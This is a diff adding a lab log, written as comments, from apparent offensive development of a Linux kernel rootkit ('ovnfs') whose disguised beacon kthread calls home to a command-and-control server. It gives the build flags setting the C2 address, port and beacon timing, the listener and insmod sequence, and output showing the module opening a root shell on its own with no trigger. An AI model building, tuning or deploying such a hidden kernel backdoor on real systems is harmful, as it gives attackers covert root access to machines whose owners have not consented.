@@ -1,0 +1,34 @@
+# Beacon call-home — VM 112 clean rollback, kernel 6.8.0-147-generic, 2026-12-09
+#
+# Purpose: the beacon kthread (modules/beacon.c) is a call-home path that does
+# not need the ICMP trigger at all. It was previously only observed indirectly
+# (kthread not enumerable, name disguised) — that proves hiding, not that the
+# callback happens. This run proves the callback.
+#
+# Build (lab-only, in a throwaway ovnfs checkout; the repo defaults stay at
+# 3600 s):
+#     make BEACON_INTERVAL=30 BEACON_STARTUP_JITTER=10 BEACON_JITTER=0 \
+#          C2_IP=127.0.0.1 C2_PORT=9443
+#   C2_IP=127.0.0.1 because the lab VM sits on the Proxmox network
+#   10.10.1.0/24, which this workstation is not on — a listener on the host
+#   would not be reachable. The listener therefore runs inside the VM.
+#   The default BEACON_INTERVAL is 3600 s, which is why this had never been
+#   exercised end to end; an hour of wall time is not practical per round.
+#
+# Sequence on a fresh rollback:
+#   1. start server/c2_session.py --listen 9443 --auto-cmd 'id'
+#   2. insmod the lab module (insmod_rc=0)
+#   3. wait 40 s — no trigger, no packet from outside
+#
+# Observed:
+#     insmod_rc=0
+#     [+] connection from 127.0.0.1:41798
+#     [+] session established
+#     # id
+#     uid=0(root) gid=0(root) groups=0(root)
+#
+# So the beacon kthread started, slept its jittered interval, and opened the
+# C2 session on its own, returning a root shell. The listener had been up for
+# only 4 s before insmod and the shell arrived inside the 40 s window, which
+# matches BEACON_STARTUP_JITTER=10 plus one interval rather than the 3600 s
+# default.
